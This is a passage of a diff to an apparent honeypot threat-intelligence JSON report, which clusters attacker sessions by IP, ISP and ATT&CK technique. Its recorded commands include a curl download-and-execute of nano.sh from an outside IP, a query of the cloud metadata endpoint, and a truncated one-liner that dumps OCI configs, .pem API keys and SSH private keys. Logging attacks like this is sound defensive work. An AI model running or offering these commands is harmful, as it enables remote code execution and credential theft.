           "country": "NL",
-          "isp": "BESTDC LIMITED",
+          "isp": "Global Communication Net Plc",
           "command_count": 1,
-          "timestamp": "2026-12-04T08:01:33.483035Z"
+          "timestamp": "2026-12-04T11:38:08.354050Z"
         },
         {
-          "session_id": "IR-45cf95a6eb6e",
-          "src_ip": "193.47.62.148",
+          "session_id": "IR-c418c3ad9fb0",
+          "src_ip": "77.239.124.150",
           "country": "NL",
-          "isp": "BESTDC LIMITED",
+          "isp": "ROCKET & MARINICA LTD",
           "command_count": 1,
-          "timestamp": "2026-12-04T10:01:38.806575Z"
+          "timestamp": "2026-12-04T12:00:03.186063Z"
+        },
+        {
+          "session_id": "IR-34651c159fb9",
+          "src_ip": "109.160.32.134",
+          "country": "NL",
+          "isp": "Global Communication Net Plc",
+          "command_count": 1,
+          "timestamp": "2026-12-04T12:00:04.466629Z"
+        },
+        {
+          "session_id": "IR-883f2fd84fff",
+          "src_ip": "109.160.32.130",
+          "country": "NL",
+          "isp": "Global Communication Net Plc",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:20:03.842671Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-011",
+      "cluster_id": "CLU-015",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
@@ -654,117 +717,62 @@
       ],
       "members": [
         {
-          "session_id": "IR-9aca0d87be80",
+          "session_id": "IR-1ed5b9fbaeba",
           "src_ip": "78.128.112.74",
           "country": "BG",
           "isp": "Lir.bg EOOD",
           "command_count": 1,
-          "timestamp": "2026-12-04T03:39:18.745716Z"
+          "timestamp": "2026-12-04T12:01:39.399684Z"
         },
         {
-          "session_id": "IR-ed0bd32f4d3c",
+          "session_id": "IR-51860831e359",
           "src_ip": "78.128.112.74",
           "country": "BG",
           "isp": "Lir.bg EOOD",
           "command_count": 1,
-          "timestamp": "2026-12-04T07:51:37.568770Z"
+          "timestamp": "2026-12-04T16:16:00.660523Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-012",
+      "cluster_id": "CLU-016",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 2,
+      "session_count": 6,
       "unique_ips": [
-        "47.184.58.103",
-        "134.122.94.122"
+        "196.251.102.210"
       ],
-      "unique_ip_count": 2,
-      "sequence_hash": "6fa4c8ac58e7a1d9",
+      "unique_ip_count": 1,
+      "sequence_hash": "cc6941761033fd4d",
       "ttps": [
         {
-          "id": "T1082",
-          "name": "System Information Discovery"
+          "id": "T1105",
+          "name": "Ingress Tool Transfer"
+        },
+        {
+          "id": "T1140",
+          "name": "Deobfuscate/Decode Files"
         }
       ],
       "representative_commands": [
-        "uname -s -m"
+        "curl -O http://196.251.102.210/nano.sh ; chmod 777 nano.sh ; ./nano.sh"
       ],
       "members": [
         {
-          "session_id": "IR-5c9e8008557a",
-          "src_ip": "134.122.94.122",
+          "session_id": "IR-cd6c2171377e",
+          "src_ip": "196.251.102.210",
           "country": "DE",
-          "isp": "DigitalOcean, LLC",
+          "isp": "Secure Internet Limited",
           "command_count": 1,
-          "timestamp": "2026-12-04T04:11:27.117342Z"
-        },
-        {
-          "session_id": "IR-e5ef2294daa5",
-          "src_ip": "47.184.58.103",
-          "country": "US",
-          "isp": "Verizon Business",
-          "command_count": 1,
-          "timestamp": "2026-12-04T10:49:05.260782Z"
+          "timestamp": "2026-12-04T12:11:29.468287Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-013",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 101,
-      "unique_ips": [
-        "168.144.58.83",
-        "77.239.124.150"
-      ],
-      "unique_ip_count": 2,
-      "sequence_hash": "7ab552f01de999cb",
-      "ttps": [
-        {
-          "id": "T1082",
-          "name": "System Information Discovery"
-        }
-      ],
-      "representative_commands": [
-        "uname -s -v -n -r -m"
-      ],
-      "members": [
-        {
-          "session_id": "IR-c2ac6e764825",
-          "src_ip": "168.144.58.83",
-          "country": "US",
-          "isp": "DigitalOcean, LLC",
-          "command_count": 1,
-          "timestamp": "2026-12-04T07:31:57.424790Z"
-        },
-        {
-          "session_id": "IR-33bd81a484e1",
-          "src_ip": "168.144.58.83",
-          "country": "US",
-          "isp": "DigitalOcean, LLC",
-          "command_count": 1,
-          "timestamp": "2026-12-04T08:02:53.006245Z"
-        },
-        {
-          "session_id": "IR-7c985d95ebd2",
-          "src_ip": "77.239.124.150",
-          "country": "NL",
-          "isp": "ROCKET & MARINICA LTD",
-          "command_count": 1,
-          "timestamp": "2026-12-04T10:47:51.076399Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-014",
+      "cluster_id": "CLU-017",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
@@ -791,12 +799,240 @@
       ],
       "members": [
         {
-          "session_id": "IR-20df1ae49ec6",
+          "session_id": "IR-9f24d18e64fd",
           "src_ip": "201.249.89.102",
           "country": "VE",
           "isp": "CANTV Servicios, Venezuela",
           "command_count": 1,
-          "timestamp": "2026-12-04T10:08:06.487044Z"
+          "timestamp": "2026-12-04T14:09:15.041455Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-018",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 171,
+      "unique_ips": [
+        "193.47.62.148",
+        "195.178.110.26"
+      ],
+      "unique_ip_count": 2,
+      "sequence_hash": "876deb10d4cf5b5c",
+      "ttps": [
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        }
+      ],
+      "representative_commands": [
+        "/bin/./uname -s -v -n -r -m"
+      ],
+      "members": [
+        {
+          "session_id": "IR-8a1932103862",
+          "src_ip": "193.47.62.148",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-04T15:13:25.732633Z"
+        },
+        {
+          "session_id": "IR-0d7518a5cb48",
+          "src_ip": "193.47.62.148",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-04T16:01:13.364748Z"
+        },
+        {
+          "session_id": "IR-cf91a9778032",
+          "src_ip": "195.178.110.26",
+          "country": "NL",
+          "isp": "TECHOFF SRV LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-04T16:56:23.259027Z"
+        },
+        {
+          "session_id": "IR-dd68921f9a06",
+          "src_ip": "195.178.110.26",
+          "country": "NL",
+          "isp": "TECHOFF SRV LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:00:41.972207Z"
+        },
+        {
+          "session_id": "IR-2f8cc827814a",
+          "src_ip": "193.47.62.148",
+          "country": "NL",
+          "isp": "BESTDC LIMITED",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:01:49.202857Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-019",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "137.184.102.54"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "758d61f26a444483",
+      "ttps": [],
+      "representative_commands": [
+        "PING"
+      ],
+      "members": [
+        {
+          "session_id": "IR-05498b2969b0",
+          "src_ip": "137.184.102.54",
+          "country": "US",
+          "isp": "DigitalOcean, LLC",
+          "command_count": 1,
+          "timestamp": "2026-12-04T17:20:55.866977Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-020",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 21,
+      "unique_ips": [
+        "161.33.190.180"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "4914d0d3239ecf92",
+      "ttps": [
+        {
+          "id": "T1105",
+          "name": "Ingress Tool Transfer"
+        },
+        {
+          "id": "T1083",
+          "name": "File & Directory Discovery"
+        }
+      ],
+      "representative_commands": [
+        "id; hostname; ls -la /root/.oci/ /home/*/.oci/ 2>/dev/null; curl -s -m5 -H \"Authorization: Bearer Oracle\" http://169.254.169.254/opc/v1/instance/ 2>/dev/null | head -c 2000"
+      ],
+      "members": [
+        {
+          "session_id": "IR-145b7d170e5d",
+          "src_ip": "161.33.190.180",
+          "country": "JP",
+          "isp": "Oracle Corporation",
+          "command_count": 1,
+          "timestamp": "2026-12-04T17:29:38.847375Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-021",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 23,
+      "unique_ips": [
+        "161.33.190.180"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "e2913aadb3e27c3e",
+      "ttps": [
+        {
+          "id": "T1021.004",
+          "name": "Remote Services: SSH"
+        },
+        {
+          "id": "T1083",
+          "name": "File & Directory Discovery"
+        },
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        }
+      ],
+      "representative_commands": [
+        "echo ==ID==; id; hostname; uname -a; echo ==OCI_CONFIG==; for f in /root/.oci/config /home/*/.oci/config /etc/oci/config $HOME/.oci/config; do echo \"--- $f\"; cat \"$f\" 2>/dev/null | head -c 4000; done; echo ==OCI_FILES==; ls -la /root/.oci /home/*/.oci $HOME/.oci 2>/dev/null; for f in /root/.oci/oci_api_key.pem /home/*/.oci/oci_api_key.pem $HOME/.oci/*.pem /home/*/*.pem /root/*.pem /opt/*/*.pem; do echo \"--- $f\"; head -c 4000 \"$f\" 2>/dev/null; done; echo ==SSHKEY==; for f in $HOME/.ssh/id_rsa $HOME/.ssh/id_e"
+      ],
+      "members": [
+        {
+          "session_id": "IR-e3672ca46019",
+          "src_ip": "161.33.190.180",
+          "country": "JP",
+          "isp": "Oracle Corporation",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:15:21.602134Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-022",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 2,
+      "unique_ips": [
+        "161.33.190.180"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "f28ad4d9090ee7d8",
+      "ttps": [],
+      "representative_commands": [
+        "id; hostname"
+      ],
+      "members": [
+        {
+          "session_id": "IR-d6b052c93ac5",
+          "src_ip": "161.33.190.180",
+          "country": "JP",
+          "isp": "Oracle Corporation",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:16:43.668341Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-023",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 12,
+      "unique_ips": [
+        "161.33.190.180"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "a56145270ce6b3be",
+      "ttps": [],
+      "representative_commands": [
+        "id"
+      ],
+      "members": [
+        {
+          "session_id": "IR-7177a73380d7",
+          "src_ip": "161.33.190.180",
+          "country": "JP",
+          "isp": "Oracle Corporation",
+          "command_count": 1,
+          "timestamp": "2026-12-04T18:25:12.246323Z"
         }
       ]
     }
